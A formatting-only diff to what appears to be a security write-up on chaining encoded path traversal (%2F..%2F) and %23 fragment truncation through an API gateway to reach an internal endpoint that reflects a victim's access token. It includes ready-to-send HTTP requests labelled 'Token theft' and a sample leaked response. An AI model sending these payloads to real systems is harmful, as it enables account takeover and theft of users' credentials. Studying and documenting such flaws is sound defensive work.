@@ -37,6 +37,7 @@ Identical response = gateway normalizes after substitution → traversal passes 
 ### Step 3 — Locate Token-Reflecting Endpoint
 
 Probe internal API for endpoint returning full request object:
+
 ```json
 {
   "request": {
@@ -49,11 +50,13 @@ Probe internal API for endpoint returning full request object:
 ### Step 4 — Construct Traversal Payload
 
 Target internal URL (leaks victim's access_token):
+
 ```
 http://127.0.0.1:<PORT>/v1/partners/<VICTIM_UUID>/statements/current?param1=value&user_id=<VICTIM_UUID>
 ```
 
 External URL with traversal (fully encoded):
+
 ```
 https://target.example.com/api/resource/view/ANYID%2F..%2F..%2F..%2Fv1%2Fpartners%2F<VICTIM_UUID>%2Fstatements%2Fcurrent%3Fparam1%3Dvalue%26user_id%3D<VICTIM_UUID>%23
 ```
@@ -61,6 +64,7 @@ https://target.example.com/api/resource/view/ANYID%2F..%2F..%2F..%2Fv1%2Fpartner
 **Critical — `%23` (`#`) fragment truncation:** Server appends own params after substituted segment. `#` makes server treat rest as fragment (discarded) → server-appended params don't corrupt injected query. `%23` survives initial parse, decoded server-side before internal URL assembly.
 
 Resulting normalized internal request:
+
 ```
 http://127.0.0.1:<PORT>/v1/partners/<VICTIM_UUID>/statements/current?param1=value&user_id=<VICTIM_UUID>
 ```
@@ -83,6 +87,7 @@ Internal service has no authz checks. Substitute any valid UUID → that user's 
 ## Example Requests
 
 **Traversal confirmation:**
+
 ```http
 GET /api/resource/view/ANYID%2F..%2FANYID HTTP/1.1
 Host: target.example.com
@@ -90,6 +95,7 @@ Cookie: session=<YOUR_SESSION>
 ```
 
 **Token theft:**
+
 ```http
 GET /api/resource/view/ANYID%2F..%2F..%2F..%2Fv1%2Fpartners%2F<VICTIM_UUID>%2Fstatements%2Fcurrent%3Fparam1%3Dvalue%26user_id%3D<VICTIM_UUID>%23 HTTP/1.1
 Host: target.example.com
@@ -97,6 +103,7 @@ Cookie: session=<YOUR_SESSION>
 ```
 
 **Vulnerable response:**
+
 ```json
 {
   "request": {
@@ -109,7 +116,7 @@ Cookie: session=<YOUR_SESSION>
 ## Key Takeaways
 
 | Technique | Detail |
-|-----------|--------|
+| ----------- | -------- |
 | Path traversal via encoded slashes | `%2F..%2F` in path inserted into internal URL; normalized server-side after substitution |
 | `%23` fragment truncation | Encoding `#` as `%23` makes assembled URL treat appended params as fragment, discarded |
 | Insecure request reflection | Endpoints serializing inbound request (including bearer) = critical even without traversal |
